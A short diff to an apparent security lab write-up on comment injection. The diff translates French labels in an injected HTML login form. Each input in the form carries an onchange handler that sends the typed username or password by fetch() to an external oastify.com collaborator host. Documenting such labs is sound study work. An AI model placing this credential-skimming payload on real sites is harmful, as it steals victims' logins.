@@ -34,12 +34,12 @@ A small form is injected into a comment. When the victim enters his/her informat
 Injected form
 
 ```html
-Utilisateur :
+User:
 <input name="username" id="username"
 onchange="fetch('https://oa2pwdff52rm383bb9abv5myepkh87ww.oastify.com?username=' + this.value)">
 <br><br>
 
-Mot de passe :
+Password:
 <input name="password" id="password" type="password"
 onchange="fetch('https://oa2pwdff52rm383bb9abv5myepkh87ww.oastify.com?password=' + this.value)">
 ```
